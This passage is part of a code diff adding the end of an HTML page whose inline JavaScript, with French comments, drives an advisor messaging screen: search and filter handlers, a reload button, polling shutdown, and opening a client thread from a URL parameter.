+        plusAnciensBtn.disabled = false;
+        texte(plusAnciensBtn, libelle);
+      });
+    });
+
+    /* ------------------------------------------------------------------
+       COMMANDES DE L'ÉCRAN
+       ------------------------------------------------------------------ */
+    rechercheEl.addEventListener("input", rendreListe);
+
+    filtreEl.addEventListener("change", function () {
+      texte(resumeEl, "Chargement…");
+      chargerListe().catch(function (err) { flash(errText(err), "error"); });
+    });
+
+    rechargerBtn.addEventListener("click", function () {
+      rechargerBtn.disabled = true;
+      flash("", "info");
+      chargerListe().then(function () {
+        flash("Liste actualisée.", "success");
+      }, function (err) {
+        flash(errText(err), "error");
+      }).then(function () {
+        rechargerBtn.disabled = false;
+      });
+    });
+
+    /* Sous 900px, les deux volets ne tiennent pas côte à côte : on revient à
+       la liste. Au-dessus, le bouton est masqué par le CSS — il n'a pas
+       d'objet quand tout est visible. */
+    retourBtn.addEventListener("click", function () {
+      layout.setAttribute("data-ek-vue", "liste");
+      try { rechercheEl.focus(); } catch (e) { /* ignoré */ }
+    });
+
+    window.addEventListener("pagehide", function () {
+      sondageFil.arreter();
+      sondageListe.arreter();
+    });
+
+    /* ------------------------------------------------------------------
+       DÉMARRAGE — et lien profond ?client=<uuid>
+       C'est par là qu'arrive le bouton « Messagerie du client » de la fiche.
+       On ouvre le fil DIRECTEMENT, sans exiger qu'il figure déjà dans la
+       corbeille : un conseiller doit pouvoir écrire le premier à un titulaire
+       qui n'a jamais rien envoyé. Un identifiant inconnu se solde par le 404
+       du serveur, affiché comme tel.
+       ------------------------------------------------------------------ */
+    var voulu = new URLSearchParams(window.location.search).get("client");
+
+    chargerListe().then(function () {
+      sondageListe.demarrer();
+    }, function () {
+      /* La colonne a déjà affiché son erreur. On démarre quand même : une
+         panne passagère se résorbe sans rechargement. */
+      sondageListe.demarrer();
+    });
+
+    if (voulu) ouvrir(voulu);
+  })();
+  </script>
+  <!-- Replie chaque texte explicatif derriere un bouton « ? ». Charge en
+       DERNIER et en defer : les scripts de la page ont deja pose leurs
+       ecouteurs, et les reponses aux actions (.msg role="status") sont
+       explicitement laissees intactes. -->
+  <script src="/shared/aide.js" defer></script>
+</body>
+</html>
